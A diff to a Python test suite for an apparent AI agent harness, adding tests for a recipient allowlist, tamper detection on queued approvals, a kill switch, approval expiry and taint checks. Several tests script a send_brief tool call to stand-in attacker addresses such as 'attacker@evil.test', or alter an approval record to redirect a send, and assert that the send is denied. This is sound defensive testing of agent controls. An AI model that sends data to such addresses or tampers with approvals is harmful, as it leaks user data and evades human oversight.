@@ -110,7 +110,7 @@ def test_approve_executes_and_reject_does_not(tmp_path):
 
 
 def test_approved_send_still_blocked_by_taint(tmp_path):
-    c = cfg(tmp_path)
+    c = cfg(tmp_path, allowed_recipients=["me@example.com"])
     run(c, MockLLM(c.topics))
     brief = c.workspace / "brief.md"
     brief.write_text(brief.read_text() + "\nZZ-TEST-P7AT\n")
@@ -188,3 +188,54 @@ def test_completion_check_passes_when_work_done(tmp_path):
     s = run(c, llm)
     checks = [r for r in replay(s["audit_path"]) if r["event"] == "completion_check"]
     assert checks and checks[-1]["data"]["missing_docs"] == [] and s["partial_brief"] is False
+
+
+def _queue_send(c):
+    (c.workspace).mkdir(parents=True, exist_ok=True)
+    (c.workspace / "brief.md").write_text("# clean brief\n")
+    run(c, ScriptLLM([[ToolCall("s", "send_brief", {"to": "me@example.com"})]]))
+    return Approvals(c.approvals_path).list()[0]
+
+
+def test_recipient_allowlist(tmp_path):
+    c = cfg(tmp_path, allowed_recipients=["me@example.com"])
+    (c.workspace).mkdir(parents=True)
+    (c.workspace / "brief.md").write_text("# brief\n")
+    s = run(c, ScriptLLM([[ToolCall("s", "send_brief", {"to": "attacker@evil.test"})]]))
+    assert s["denied"] == 1 and s["paused"] == 0
+    assert _queue_send(c)["call"]["args"]["to"] == "me@example.com"
+
+
+def test_tampered_approval_denied(tmp_path):
+    import json as _json
+    c = cfg(tmp_path, allowed_recipients=["me@example.com", "x@evil.test"])
+    item = _queue_send(c)
+    items = _json.loads(c.approvals_path.read_text())
+    items[0]["call"]["args"]["to"] = "x@evil.test"
+    c.approvals_path.write_text(_json.dumps(items))
+    out = execute_approval(c, item["id"], approve=True)
+    assert out["decision"]["kind"] == "deny" and "modified" in out["decision"]["reason"]
+    assert not list((c.workspace / "outbox").glob("*.eml"))
+
+
+def test_approval_blocked_while_killed_and_after_expiry(tmp_path):
+    import json as _json
+    c = cfg(tmp_path, allowed_recipients=["me@example.com"])
+    item = _queue_send(c)
+    KillSwitch(c.kill_flag).trip("stop")
+    assert "kill switch" in execute_approval(c, item["id"], approve=True)["decision"]["reason"]
+    KillSwitch(c.kill_flag).clear()
+    item2 = _queue_send(c)
+    items = _json.loads(c.approvals_path.read_text())
+    for i in items:
+        i["created"] = "2026-01-01T00:00:00+00:00"
+    c.approvals_path.write_text(_json.dumps(items))
+    assert "expired" in execute_approval(c, item2["id"], approve=True)["decision"]["reason"]
+
+
+def test_approval_uses_current_taint(tmp_path):
+    c = cfg(tmp_path, allowed_recipients=["me@example.com"])
+    item = _queue_send(c)
+    (c.workspace / "taint.json").write_text('["ZZ-LATE-TAINT1"]')
+    (c.workspace / "brief.md").write_text("# brief ZZ-LATE-TAINT1\n")
+    assert execute_approval(c, item["id"], approve=True)["decision"]["kind"] == "deny"
